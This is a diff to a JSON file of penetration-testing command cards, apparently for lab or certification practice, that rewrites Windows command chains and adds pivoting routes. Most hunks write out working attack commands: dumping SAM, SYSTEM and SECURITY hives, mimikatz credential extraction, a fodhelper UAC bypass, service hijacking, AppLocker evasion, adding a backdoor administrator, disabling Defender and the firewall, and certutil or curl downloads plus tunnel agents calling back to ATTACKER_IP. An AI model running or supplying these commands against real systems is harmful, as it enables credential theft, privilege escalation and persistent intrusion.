@@ -225,8 +225,8 @@
     "note": "Prints no IP address. Add ip addr before screenshotting, or the shot is missing a required element."
    },
    {
-    "cmd": "type C:\\Users\\*\\Desktop\\local.txt & whoami & hostname",
-    "explanation": "Low-privilege flag on Windows",
+    "cmd": "cmd /c \"type C:\\Users\\*\\Desktop\\local.txt & whoami & hostname\"",
+    "explanation": "Low-privilege flag on Windows. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
     "note": "Prints no IP address, so add ipconfig. cmd.exe will not reliably expand a wildcard in the directory part of the path - substitute the real username if it errors."
    }
   ],
@@ -11837,8 +11837,8 @@
     "explanation": "Windows: locate it"
    },
    {
-    "cmd": "type C:\\Users\\<user>\\Desktop\\local.txt & whoami & hostname & ipconfig",
-    "explanation": "Windows: contents + identity + IP in one frame"
+    "cmd": "cmd /c \"type C:\\Users\\<USER>\\Desktop\\local.txt & whoami & hostname & ipconfig\"",
+    "explanation": "Windows: contents + identity + IP in one frame. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt"
    }
   ],
   "links": [
@@ -16434,8 +16434,8 @@
     "explanation": "Confirm you actually hold SeBackupPrivilege"
    },
    {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak",
-    "explanation": "Save the SAM and SYSTEM hives to disk using that privilege"
+    "cmd": "cmd /c \"reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak\"",
+    "explanation": "Save the SAM and SYSTEM hives to disk using that privilege. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt"
    },
    {
     "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak LOCAL",
@@ -17135,8 +17135,8 @@
     "env": "windows"
    },
    {
-    "cmd": "reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated & reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
-    "explanation": "AlwaysInstallElevated -> its card, only if both keys are 1. winPEAS flags it when one is set, which is the commonest false friend",
+    "cmd": "cmd /c \"reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated & reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated\"",
+    "explanation": "AlwaysInstallElevated -> its card, only if both keys are 1. winPEAS flags it when one is set, which is the commonest false friend. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
     "env": "windows"
    },
    {
@@ -17155,9 +17155,16 @@
     "env": "windows"
    },
    {
-    "cmd": "cmdkey /list & reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v DefaultPassword",
-    "explanation": "Any credential line -> Password hunting on Windows, then the new-credential loop: try it on every service and every other host before escalating here",
-    "env": "windows"
+    "env": "windows",
+    "cmd": "",
+    "step": true,
+    "explanation": "Saved credentials (cmdkey) and the autologon password in Winlogon: both lines live on the Password hunting card",
+    "links": [
+     [
+      "v3-sa-41",
+      "Password hunting on Windows"
+     ]
+    ]
    },
    {
     "cmd": "netstat -ano | findstr LISTENING | findstr 127.0.0.1",
@@ -17636,8 +17643,8 @@
     "note": "Overwrites the service binary path - note the original to restore it."
    },
    {
-    "cmd": "sc.exe stop <ServiceName> && sc.exe start <ServiceName>",
-    "explanation": "Restart the service to execute your payload as its account",
+    "cmd": "cmd /c \"sc.exe stop <ServiceName> && sc.exe start <ServiceName>\"",
+    "explanation": "Restart the service to execute your payload as its account. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
     "note": "Needs permission to stop/start it, or a reboot you can trigger."
    }
   ],
@@ -17734,8 +17741,8 @@
     "env": "kali"
    },
    {
-    "cmd": "copy Vuln.exe \"C:\\Program Files\\Vuln.exe\" && sc.exe stop <ServiceName> && sc.exe start <ServiceName>",
-    "explanation": "Place the binary at the probed path and restart the service to trigger it"
+    "cmd": "cmd /c \"copy Vuln.exe \"C:\\Program Files\\Vuln.exe\" && sc.exe stop <ServiceName> && sc.exe start <ServiceName>\"",
+    "explanation": "Place the binary at the probed path and restart the service to trigger it. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt"
    }
   ],
   "conditional": {
@@ -17762,8 +17769,8 @@
     "explanation": "Place the DLL where the target looks for it (the missing/hijackable name)"
    },
    {
-    "cmd": "sc.exe stop <ServiceName> && sc.exe start <ServiceName>",
-    "explanation": "Restart the service to force it to load your DLL"
+    "cmd": "cmd /c \"sc.exe stop <ServiceName> && sc.exe start <ServiceName>\"",
+    "explanation": "Restart the service to force it to load your DLL. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt"
    }
   ],
   "links": [
@@ -18114,7 +18121,15 @@
   ],
   "alternatives": [
    {
-    "cmd": "reg add \"HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command\" /v DelegateExecute /t REG_SZ /d \"\" /f && reg add \"HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command\" /ve /t REG_SZ /d \"powershell -e <B64>\" /f && start C:\\Windows\\System32\\fodhelper.exe",
+    "cmd": "reg add \"HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command\" /v DelegateExecute /t REG_SZ /d \"\" /f",
+    "explanation": "fodhelper UAC bypass: a Medium-integrity administrator becomes High without a prompt. Delete the key afterwards - three lines in order, not an & chain (quotes inside)"
+   },
+   {
+    "cmd": "reg add \"HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command\" /ve /t REG_SZ /d \"powershell -e <B64>\" /f",
+    "explanation": "fodhelper UAC bypass: a Medium-integrity administrator becomes High without a prompt. Delete the key afterwards"
+   },
+   {
+    "cmd": "start C:\\Windows\\System32\\fodhelper.exe",
     "explanation": "fodhelper UAC bypass: a Medium-integrity administrator becomes High without a prompt. Delete the key afterwards"
    },
    {
@@ -18702,8 +18717,8 @@
     "route": "RDP session on the box"
    },
    {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
-    "explanation": "Save the three hives - nothing for AV to catch",
+    "cmd": "cmd /c \"reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec\"",
+    "explanation": "Save the three hives - nothing for AV to catch. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
     "section": "DUMP",
     "route": "RDP session on the box",
     "fallback": true,
@@ -18844,8 +18859,8 @@
   "description": "Multiple ways to get local account hashes. Always try reg save first (simplest). Volume Shadow Copy if reg save fails. These hashes enable pass-the-hash to other machines.",
   "commands": [
    {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak",
-    "explanation": "Simplest method: save the SAM and SYSTEM hives with reg save (needs admin)"
+    "cmd": "cmd /c \"reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak\"",
+    "explanation": "Simplest method: save the SAM and SYSTEM hives with reg save (needs admin). Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt"
    },
    {
     "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak LOCAL",
@@ -19939,8 +19954,8 @@
     "explanation": "SSH said [+]: a shell on the Linux member, or on a Windows host with OpenSSH, as the domain user"
    },
    {
-    "cmd": "type C:\\Users\\'<USER>'\\Desktop\\local.txt & whoami & hostname & ipconfig",
-    "explanation": "In the interactive shell on the host: the flag first, then the proof lines the report needs - the flag is read on the host, never from Kali",
+    "cmd": "cmd /c \"type C:\\Users\\<USER>\\Desktop\\local.txt & whoami & hostname & ipconfig\"",
+    "explanation": "In the interactive shell on the host: the flag first, then the proof lines the report needs - the flag is read on the host, never from Kali. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
     "note": "local.txt is read in an interactive shell on the host; the three proof lines go in the screenshot with it",
     "env": "windows"
    },
@@ -20324,8 +20339,8 @@
     "route": "A shell on the box"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"log C:\\Windows\\Temp\\mk.txt\" \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
-    "explanation": "LSASS logons (cleartext, NT hashes of everyone logged on), the local SAM and LSA secrets (service-account passwords) in one run. Needs an elevated or SYSTEM shell · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot",
+    "cmd": "C:\\Windows\\Temp\\mk.exe \"log C:\\Windows\\Temp\\mk.txt\" \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"lsadump::cache\" \"exit\"",
+    "explanation": "LSASS logons (cleartext, NT hashes of everyone logged on), the local SAM and LSA secrets (service-account passwords) in one run. Needs an elevated or SYSTEM shell · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot · lsadump::cache: cached domain logons (DCC2) of users who signed in here - crack with hashcat -m 2100, they cannot be passed. Paste the mk.txt into Loot: the MsCacheV2 lines go in as DCC2 creds",
     "section": "DUMP",
     "route": "A shell on the box"
    },
@@ -20436,8 +20451,8 @@
     "route": "RDP session on the box"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"log C:\\Windows\\Temp\\mk.txt\" \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
-    "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot",
+    "cmd": "C:\\Windows\\Temp\\mk.exe \"log C:\\Windows\\Temp\\mk.txt\" \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"lsadump::cache\" \"exit\"",
+    "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot · lsadump::cache: cached domain logons (DCC2) of users who signed in here - crack with hashcat -m 2100, they cannot be passed. Paste the mk.txt into Loot: the MsCacheV2 lines go in as DCC2 creds",
     "section": "DUMP",
     "route": "RDP session on the box"
    },
@@ -20455,8 +20470,8 @@
     "route": "RDP session on the box"
    },
    {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
-    "explanation": "Save the three hives - nothing for AV to catch",
+    "cmd": "cmd /c \"reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec\"",
+    "explanation": "Save the three hives - nothing for AV to catch. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
     "section": "DUMP",
     "route": "RDP session on the box",
     "fallback": true,
@@ -20600,13 +20615,20 @@
   "description": "Ligolo-ng creates a tunnel through a DUAL-HOMED host (one with 2+ NICs). First find one — not every box is dual-homed. Run ipconfig/route print to check BEFORE deploying the agent. If the box has only 1 NIC on your subnet, skip it and look for another pivot host.",
   "commands": [
    {
+    "cmd": "",
+    "step": true,
+    "explanation": "Ligolo-ng, the whole recipe - pick your route (RDP, PowerShell or cmd rev shell, evil-winrm, creds only, Linux), upload the agent, run it, autoroute - is on the Reference card. Go there; this card only starts the proxy",
+    "links": [
+     [
+      "v3-pivot-0",
+      "Ligolo-ng — pick your route, upload, run, autoroute"
+     ]
+    ]
+   },
+   {
     "cmd": "sudo ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
     "explanation": "Start the proxy and wait for the agent to call back on 11601",
     "env": "kali"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
-    "explanation": "[WIN] Run the agent on the target so it connects out to you. -ignore-cert for the self-signed proxy cert"
    }
   ],
   "links": [
@@ -20670,12 +20692,7 @@
     "when": "Agent will not call back, or will not run - outbound to 11601 is filtered or the binary is wrong for the architecture. Try the SOCKS alternatives."
    }
   ],
-  "alternatives": [
-   {
-    "cmd": "autoroute",
-    "explanation": "[LIGOLO PROXY] Pick the internal subnet, Create new interface, Start. The full recipe, every upload route and the listeners are on the Pivoting reference card"
-   }
-  ],
+  "alternatives": [],
   "conditional": {
    "when": "you need to reach a subnet you cannot route to, and you hold access on a host that may sit on both"
   },
@@ -20707,11 +20724,16 @@
    },
    {
     "cmd": "./chisel client ATTACKER_IP:8000 R:socks",
-    "explanation": "Chisel client on the target, opening a reverse SOCKS proxy back through that connection"
+    "explanation": "Chisel client on a LINUX target, reverse SOCKS back through the connection. It opens socks5 on KALI 127.0.0.1:1080 (chisel prints \"Listening on 127.0.0.1:1080\" on the server side)"
    },
    {
-    "cmd": "proxychains4 nxc smb 172.16.0.10",
-    "explanation": "Run your tools through the proxy. Note which local port chisel actually opened before trusting proxychains"
+    "cmd": "grep -n '^socks' /etc/proxychains4.conf; sudo sed -i 's/^socks[45] .*/socks5 127.0.0.1 1080/' /etc/proxychains4.conf",
+    "explanation": "Point proxychains at the port your tunnel opened: 1080 for chisel R:socks and for ssh -R 1080; 9050 for ssh -D 9050 (the file default). A wrong port here looks like the tunnel being dead",
+    "env": "kali"
+   },
+   {
+    "cmd": "proxychains4 -q nxc smb '<INTERNAL_IP>'",
+    "explanation": "Run Kali tools through the proxy once proxychains4.conf points at the right port (previous step)"
    }
   ],
   "links": [
@@ -20791,24 +20813,33 @@
   ],
   "alternatives": [
    {
-    "cmd": "rustscan.exe -a <INTERNAL_IP> --ulimit 5000",
-    "explanation": "Port scanning from a Windows pivot without uploading nmap. Follow it with nmap -sCV through the tunnel for versions"
+    "cmd": "certutil -urlcache -split -f http://ATTACKER_IP:8081/chisel.exe C:\\Windows\\Temp\\chisel.exe",
+    "explanation": "[WIN] Chisel client on a Windows target: pull chisel.exe from ~/evil (cd ~/evil && python3 -m http.server 8081). evil-winrm: upload chisel.exe C:/Windows/Temp/chisel.exe · RDP: copy \\\\tsclient\\evil\\chisel.exe C:\\Windows\\Temp\\"
    },
    {
-    "cmd": "ssh -o ProxyCommand='ncat --proxy-type socks5 --proxy 127.0.0.1:1080 %h %p' '<USER>'@'<INTERNAL_IP>'",
-    "explanation": "SSH through a SOCKS proxy without proxychains - useful when proxychains mangles the session",
+    "cmd": "start /b C:\\Windows\\Temp\\chisel.exe client ATTACKER_IP:8000 R:socks",
+    "explanation": "[WIN] Same reverse SOCKS from Windows. start /b on a cmd rev shell so the client does not take your prompt; from PowerShell use Start-Process -WindowStyle Hidden"
+   },
+   {
+    "cmd": "proxychains4 -q nmap -sT -Pn --top-ports 100 '<INTERNAL_IP>'",
+    "explanation": "Scan the internal host through the SOCKS tunnel: TCP connect only (-sT), no ping (-Pn), no SYN - SOCKS carries full TCP connections and nothing else. -q quiets the proxychains lines",
     "env": "kali"
    },
    {
     "cmd": "ssh -D 9050 user@$IP",
-    "explanation": "Dynamic SOCKS proxy over SSH - the zero-install version when you already have SSH credentials on the pivot",
+    "explanation": "Dynamic SOCKS over SSH when the target runs sshd and you have a login - opens socks5 on KALI 127.0.0.1:9050 (the proxychains default); no upload",
     "note": "Listens on 127.0.0.1:9050, which happens to match the proxychains default.",
     "env": "kali"
    },
    {
-    "cmd": "ssh -L 445:172.16.0.10:445 user@$IP",
-    "explanation": "Forward a single internal service to a local port, no proxychains needed",
+    "cmd": "ssh -L 4445:'<INTERNAL_IP>':445 '<USER>'@$IP",
+    "explanation": "Forward one internal service to a local port, no proxychains: then nxc smb 127.0.0.1 --port 4445. A local port under 1024 (-L 445:...) needs sudo ssh",
     "note": "The cleanest option when you want exactly one service on one internal host.",
+    "env": "kali"
+   },
+   {
+    "cmd": "ssh -o ProxyCommand='ncat --proxy-type socks5 --proxy 127.0.0.1:1080 %h %p' '<USER>'@'<INTERNAL_IP>'",
+    "explanation": "SSH through a SOCKS proxy without proxychains - useful when proxychains mangles the session",
     "env": "kali"
    },
    {
@@ -20817,14 +20848,13 @@
     "note": "Needs Python on the pivot host and SSH credentials. No proxychains, so tools behave normally."
    },
    {
+    "cmd": "ssh.exe -N -R 1080 '<KALI_USER>'@ATTACKER_IP",
+    "explanation": "[WIN] Reverse dynamic SOCKS from a Windows 10+ target with the built-in OpenSSH client: opens socks5 on KALI 127.0.0.1:1080. Puts your Kali SSH password on the target - use a throwaway Kali user (sudo useradd -m pivot) and start sshd. plink has no reverse-dynamic mode: -D there opens SOCKS on the TARGET, which is useless from Kali"
+   },
+   {
     "cmd": "plink.exe -ssh -l kali -pw kali -R 9999:127.0.0.1:9999 ATTACKER_IP",
     "explanation": "[WIN] Reverse port forward from a legacy Windows host with no OpenSSH",
     "note": "Needs an SSH server running on your Kali. The password is on the command line and visible in process listings on the target."
-   },
-   {
-    "cmd": "plink.exe -ssh -D 1080 -l kali -pw kali ATTACKER_IP",
-    "explanation": "[WIN] SOCKS proxy from a Windows host with no SSH client",
-    "note": "Needs an SSH server on your Kali. plink.exe ships with Kali's windows-resources binaries."
    }
   ],
   "conditional": {
@@ -24052,8 +24082,13 @@
     "explanation": "If NTLM is refused anywhere, a ticket instead: see Golden & Silver Tickets for making one from the krbtgt hash. Needs the DC's FQDN in /etc/hosts"
    },
    {
-    "cmd": "net group \"Domain Admins\" /domain & net user /domain",
+    "cmd": "net group \"Domain Admins\" /domain",
     "explanation": "For the report: the DA membership and user list as you found them. Change nothing - adding yourself to Domain Admins is not needed and reads badly",
+    "env": "windows"
+   },
+   {
+    "cmd": "net user /domain",
+    "explanation": "Every domain account - its own line, not an & chain (quotes in the first one)",
     "env": "windows"
    },
    {
@@ -24564,8 +24599,8 @@
     "explanation": "Runs on KALI. The authenticated form of the SMB server, which Windows 10 and later require"
    },
    {
-    "cmd": "net use \\\\ATTACKER_IP\\share /user:test test && copy \\\\ATTACKER_IP\\share\\tool.exe C:\\Windows\\Temp\\",
-    "explanation": "Runs on the TARGET. Authenticate to the share first, then copy"
+    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\share /user:test test && copy \\\\ATTACKER_IP\\share\\tool.exe C:\\Windows\\Temp\\\"",
+    "explanation": "Runs on the TARGET. Authenticate to the share first, then copy. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt"
    },
    {
     "cmd": "bitsadmin /transfer job /download /priority normal http://ATTACKER_IP:8081/shell.exe C:\\Users\\Public\\shell.exe",
@@ -25120,23 +25155,35 @@
   "workflow": true,
   "commands": [
    {
-    "cmd": "net user atlas 'Passw0rd!2026' /add && net localgroup Administrators atlas /add && net localgroup \"Remote Desktop Users\" atlas /add",
+    "cmd": "net user atlas 'Passw0rd!2026' /add",
+    "explanation": "Your own local admin, also allowed on RDP. Use it for every later login so the shell you exploited with can die. Record user and password in Loot, works-on RDP and WinRM - one line per command, in order (quotes inside, so no cmd /c chain)"
+   },
+   {
+    "cmd": "net localgroup Administrators atlas /add",
+    "explanation": "Your own local admin, also allowed on RDP. Use it for every later login so the shell you exploited with can die. Record user and password in Loot, works-on RDP and WinRM"
+   },
+   {
+    "cmd": "net localgroup \"Remote Desktop Users\" atlas /add",
     "explanation": "Your own local admin, also allowed on RDP. Use it for every later login so the shell you exploited with can die. Record user and password in Loot, works-on RDP and WinRM"
    },
    {
     "cmd": "netsh advfirewall set allprofiles state off",
     "explanation": "Firewall off on every profile. If policy puts it back, add rules instead: netsh advfirewall firewall add rule name=rdp dir=in action=allow protocol=tcp localport=3389"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\" /v fDenyTSConnections /t REG_DWORD /d 0 /f",
+    "explanation": "Enable RDP and its firewall group. Then from Kali: xfreerdp3 /v:$IP /u:atlas /p:'Passw0rd!2026' /cert:ignore /dynamic-resolution +clipboard /drive:evil,/home/mark/evil - the drive share puts ~/evil on the box as \\\\tsclient\\evil - one line per command, in order (quotes inside, so no cmd /c chain)"
    },
    {
-    "cmd": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\" /v fDenyTSConnections /t REG_DWORD /d 0 /f && netsh advfirewall firewall set rule group=\"remote desktop\" new enable=yes",
+    "cmd": "netsh advfirewall firewall set rule group=\"remote desktop\" new enable=yes",
     "explanation": "Enable RDP and its firewall group. Then from Kali: xfreerdp3 /v:$IP /u:atlas /p:'Passw0rd!2026' /cert:ignore /dynamic-resolution +clipboard /drive:evil,/home/mark/evil - the drive share puts ~/evil on the box as \\\\tsclient\\evil"
    },
    {
     "cmd": "powershell -c \"Set-MpPreference -DisableRealtimeMonitoring $true; Set-MpPreference -DisableIOAVProtection $true; Add-MpPreference -ExclusionPath C:\\Windows\\Temp\"",
     "explanation": "Defender real-time off and C:\\Windows\\Temp excluded, so mimikatz and nc.exe stop vanishing. Tamper Protection on a current build blocks this - then rely on the exclusion path or run tools from the \\\\tsclient share"
-   }
-  ],
-  "alternatives": [
+   },
    {
     "cmd": "powershell -c \"Enable-PSRemoting -Force; Set-Item WSMan:\\localhost\\Service\\Auth\\Basic $true; Set-Item WSMan:\\localhost\\Service\\AllowUnencrypted $true\"",
     "explanation": "WinRM on, so evil-winrm -i $IP -u atlas -p 'Passw0rd!2026' works from Kali as a second way in"
@@ -25697,7 +25744,7 @@
     "cmd": "",
     "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
     "section": "UPLOAD",
-    "route": "WIN · RDP / cmd",
+    "route": "WIN · RDP",
     "env": "kali",
     "step": true
    },
@@ -25705,7 +25752,7 @@
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
     "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
     "section": "UPLOAD",
-    "route": "WIN · RDP / cmd",
+    "route": "WIN · RDP",
     "env": "kali",
     "fallback": true,
     "useWhen": "Remmina is not set up"
@@ -25714,13 +25761,13 @@
     "cmd": "copy \\\\tsclient\\evil\\agent.exe C:\\Windows\\Temp\\agent.exe",
     "explanation": "On the box: the agent from the shared drive",
     "section": "UPLOAD",
-    "route": "WIN · RDP / cmd"
+    "route": "WIN · RDP"
    },
    {
     "cmd": "certutil -urlcache -split -f http://ATTACKER_IP:8081/agent.exe C:\\Windows\\Temp\\agent.exe",
     "explanation": "Pull it over HTTP instead",
     "section": "UPLOAD",
-    "route": "WIN · RDP / cmd",
+    "route": "WIN · RDP",
     "fallback": true,
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
    },
@@ -25728,56 +25775,88 @@
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/agent.exe -OutFile C:\\Windows\\Temp\\agent.exe\"",
     "explanation": "The PowerShell form",
     "section": "UPLOAD",
-    "route": "WIN · RDP / cmd",
+    "route": "WIN · RDP",
     "fallback": true
    },
    {
     "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)\"",
     "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "RUN",
-    "route": "WIN · RDP / cmd"
+    "route": "WIN · RDP"
    },
    {
     "cmd": "taskkill /F /IM agent.exe 2>nul",
     "section": "RUN",
-    "route": "WIN · RDP / cmd",
+    "route": "WIN · RDP",
     "explanation": "Clear any stale agent from a previous attempt"
    },
    {
     "cmd": "C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
     "section": "RUN",
-    "route": "WIN · RDP / cmd",
+    "route": "WIN · RDP",
     "explanation": "Run it in its own cmd window. -ignore-cert because the proxy certificate is self-signed"
    },
    {
     "cmd": "iwr http://ATTACKER_IP:8081/agent.exe -OutFile C:\\Windows\\Temp\\agent.exe",
     "section": "UPLOAD",
-    "route": "WIN · PowerShell / rev shell",
+    "route": "WIN · PowerShell rev shell",
     "explanation": "Pull the agent from your HTTP server"
    },
    {
     "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)\"",
     "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "RUN",
-    "route": "WIN · PowerShell / rev shell"
+    "route": "WIN · PowerShell rev shell"
    },
    {
     "cmd": "Get-Process agent -ErrorAction SilentlyContinue | Stop-Process -Force",
     "section": "RUN",
-    "route": "WIN · PowerShell / rev shell",
+    "route": "WIN · PowerShell rev shell",
     "explanation": "Kill any stale agent first"
    },
    {
     "cmd": "Start-Process -FilePath C:\\Windows\\Temp\\agent.exe -ArgumentList \"-connect ATTACKER_IP:11601 -ignore-cert\" -WindowStyle Hidden",
     "section": "RUN",
-    "route": "WIN · PowerShell / rev shell",
+    "route": "WIN · PowerShell rev shell",
     "explanation": "Start it backgrounded, so the shell you are in does not hang"
    },
    {
     "cmd": "Get-Process agent",
     "section": "RUN",
-    "route": "WIN · PowerShell / rev shell",
+    "route": "WIN · PowerShell rev shell",
     "explanation": "Confirm it is running before you go to the proxy console"
+   },
+   {
+    "cmd": "certutil -urlcache -split -f http://ATTACKER_IP:8081/agent.exe C:\\Windows\\Temp\\agent.exe",
+    "explanation": "Pull the agent from ~/evil (http.server 8081 above)",
+    "section": "UPLOAD",
+    "route": "WIN · cmd rev shell"
+   },
+   {
+    "cmd": "curl http://ATTACKER_IP:8081/agent.exe -o C:\\Windows\\Temp\\agent.exe",
+    "explanation": "curl.exe ships with Windows 10+; in cmd it is the real curl, so -o",
+    "section": "UPLOAD",
+    "route": "WIN · cmd rev shell",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it",
+    "section": "RUN",
+    "route": "WIN · cmd rev shell"
+   },
+   {
+    "cmd": "taskkill /F /IM agent.exe 2>nul",
+    "explanation": "Kill a stale agent from an earlier attempt first - two agents on one proxy confuse the session list",
+    "section": "RUN",
+    "route": "WIN · cmd rev shell"
+   },
+   {
+    "cmd": "start /b C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
+    "explanation": "start /b runs it in the background: a foreground agent takes the reverse shell with it and you lose the prompt until it dies",
+    "section": "RUN",
+    "route": "WIN · cmd rev shell"
    },
    {
     "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
@@ -26965,8 +27044,8 @@
     "explanation": "LSA secrets only. This is where a service account's cleartext password turns up when one is stored"
    },
    {
-    "cmd": "reg save HKLM\\SAM sam.bak && reg save HKLM\\SYSTEM sys.bak && reg save HKLM\\SECURITY sec.bak",
-    "explanation": "[WIN] Save the hives on the target itself, for when remote dumping is blocked",
+    "cmd": "cmd /c \"reg save HKLM\\SAM sam.bak && reg save HKLM\\SYSTEM sys.bak && reg save HKLM\\SECURITY sec.bak\"",
+    "explanation": "[WIN] Save the hives on the target itself, for when remote dumping is blocked. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
     "note": "Needs an elevated shell on the host; the SAM and SECURITY hives cannot be read otherwise. Exfiltrate all three .bak files, then extract on Kali."
    },
    {
@@ -27350,8 +27429,8 @@
     "explanation": "Ask first. FullLanguage means you are not constrained and most of this card is unnecessary; ConstrainedLanguage is what blocks the usual tooling"
    },
    {
-    "cmd": "copy payload.exe C:\\Windows\\Tasks\\payload.exe && C:\\Windows\\Tasks\\payload.exe",
-    "explanation": "Execute from a writable directory inside an allowed path. This only helps against a path-based rule"
+    "cmd": "cmd /c \"copy payload.exe C:\\Windows\\Tasks\\payload.exe && C:\\Windows\\Tasks\\payload.exe\"",
+    "explanation": "Execute from a writable directory inside an allowed path. This only helps against a path-based rule. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt"
    }
   ],
   "links": [
@@ -27397,8 +27476,8 @@
     "note": "Requires the PowerShell 2 engine and .NET 2.0, both absent from modern patched Windows. Historical on current systems."
    },
    {
-    "cmd": "copy C:\\Windows\\System32\\cmd.exe C:\\Windows\\Tasks\\svchost.exe && C:\\Windows\\Tasks\\svchost.exe",
-    "explanation": "Give a copy of cmd.exe an allowed name in an allowed path",
+    "cmd": "cmd /c \"copy C:\\Windows\\System32\\cmd.exe C:\\Windows\\Tasks\\svchost.exe && C:\\Windows\\Tasks\\svchost.exe\"",
+    "explanation": "Give a copy of cmd.exe an allowed name in an allowed path. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
     "note": "Defeats a name or path rule only. A publisher or hash rule is unaffected."
    }
   ],
@@ -28297,8 +28376,8 @@
     "note": "<USER> is a placeholder - substitute the real username."
    },
    {
-    "cmd": "type C:\\Users\\<USER>\\Desktop\\local.txt & whoami & hostname & ipconfig",
-    "explanation": "Windows low-privilege proof",
+    "cmd": "cmd /c \"type C:\\Users\\<USER>\\Desktop\\local.txt & whoami & hostname & ipconfig\"",
+    "explanation": "Windows low-privilege proof. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
